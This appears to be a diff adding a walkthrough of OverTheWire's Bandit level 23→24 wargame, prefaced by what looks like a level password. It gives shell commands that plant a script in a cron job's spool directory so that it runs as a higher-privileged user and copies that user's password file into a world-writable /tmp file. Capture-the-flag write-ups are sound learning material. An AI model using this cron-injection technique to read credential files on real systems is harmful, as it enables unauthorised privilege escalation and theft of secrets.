@@ -1,0 +1,53 @@
+gb8KRRCsshuZXI0tUuR6ypOFjiZbf3G8
+
+the script executes every script in the directory after every min and deletes it after every second
+
+
+In Bandit Level 23 → 24, the goal is to obtain the password for user bandit24 by exploiting a cron job that executes scripts with elevated privileges. [1, 2]
+1. Locate the Scheduled Task
+Navigate to /etc/cron.d/ to identify the cron job for the next level. [1, 3]
+
+ls /etc/cron.d/
+cat /etc/cron.d/cronjob_bandit24
+
+The output shows that every minute, the script /usr/bin/cronjob_bandit24.sh is executed as user bandit24. [4, 5]
+2. Analyze the Script Logic
+Read the target script to understand how it processes files. [4, 5]
+
+cat /usr/bin/cronjob_bandit24.sh
+
+Key findings from the script:
+
+* It changes the directory to /var/spool/bandit24/foo.
+* It loops through all files in that directory.
+* If a file is owned by bandit23, it executes that file and then immediately deletes it. [1, 4, 5, 6]
+
+3. Exploit via Script Injection [3]
+Since the cron job runs as bandit24, any script you place in that directory (that you own) will be executed with bandit24's permissions, allowing you to read the restricted password file at /etc/bandit_pass/bandit24. [1, 4, 5]
+Step-by-Step Execution:
+
+   1. Create a workspace: Create a temporary directory where you have write access.
+
+   mkdir /tmp/my_exploit
+   chmod 777 /tmp/my_exploit
+   cd /tmp/my_exploit
+
+   2. Write the payload: Create a script that reads the password and saves it to your temporary folder.
+
+   echo '#!/bin/bash' > exploit.sh
+   echo 'cat /etc/bandit_pass/bandit24 > /tmp/my_exploit/pass' >> exploit.sh
+
+   3. Set permissions: Ensure the script is executable and the output file/directory is world-writable so the bandit24 user can write the result.
+
+   chmod 777 exploit.sh
+   touch pass
+   chmod 666 pass
+
+   4. Trigger the cron job: Copy your script to the spool directory.
+
+   cp exploit.sh /var/spool/bandit24/foo/
+
+   5. Retrieve the password: Wait up to 60 seconds for the cron job to run, then check your output file.
+
+   cat /tmp/my_exploit/pass
+
